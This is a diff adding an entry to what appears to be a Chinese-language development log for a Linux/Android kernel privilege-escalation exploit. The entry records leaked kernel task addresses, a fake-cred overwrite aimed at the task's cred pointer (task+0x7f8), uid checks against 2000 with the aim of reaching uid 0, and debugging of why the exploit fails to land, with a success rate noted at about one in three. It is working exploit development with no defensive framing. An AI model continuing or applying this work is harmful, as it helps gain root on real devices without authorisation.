@@ -10526,3 +10526,25 @@ KP2138  07:09:09  fault=003dc030bdac4cfa  pc=rb_erase_cached+0x20            ←
    回写之后，靶 = 本进程某线程的 cred；再配合已修好的 `w-uid` 判据，
    只要落地就能看到 `w-uid=0`（该线程自己）或 `fv-HIT`（若恰是主线程）。
 ```
+
+## A656（round 1279）★★ 回写生效：gtask 现在 == gcur（靶终于指向"本进程采到的那个 task"）
+```
+原始（连续两轮，p144=a38494be，采集完整）：
+  leak-start|w-leak(late) ok=0 gcur=ffffffc0f9cd1e80|
+  gtask-relink gtask=ffffffc0f9cd1e80 (from W leak)|
+  fakecredlow cred=ffffff803bca3c60 val=ffffff803bca3c60 tgt=ffffffc0f9cd2678 gtask=ffffffc0f9cd1e80|
+  trig-verify uid=2000|trig-ret=0|w-uid=2000|selfcomm=[glfZ]|maincomm=[glfZ]|fv-done nohit
+
+  leak-start|w-leak(late) ok=0 gcur=ffffffc0e2b1eac0|gtask-relink gtask=ffffffc0e2b1eac0|…|w-uid=2000
+
+⇒ ① tgt = gtask + 0x7f8 精确成立（ffffffc0f9cd2678 - ffffffc0f9cd1e80 = 0x7f8）
+⇒ ② tgt 与 gtask 现已一致，**"靶来源不明"这一条已修掉**
+⇒ ③ 这两轮 uid 都是 2000（w / main / trig 三处都看得到，判据已无盲区）
+
+【为什么"应该成功"却没成功 —— 两个待分层的原因】
+  原因A：这两轮根本没落地（落地率约 1/3，样本还不够）。
+  原因B：leak 采到的 current 不是 W（虽然 mode 4 是在 W 里循环 getuid，理论应采到 W）。
+  区分手段：看是否出现 panic/落地签名；若连续 6~10 轮都是干净返回且 w-uid=2000，
+            则基本可判"未落地"，而不是"打错人"（因为打错人至少会在别处崩）。
+★ 继续累计样本中，不再改配置。
+```
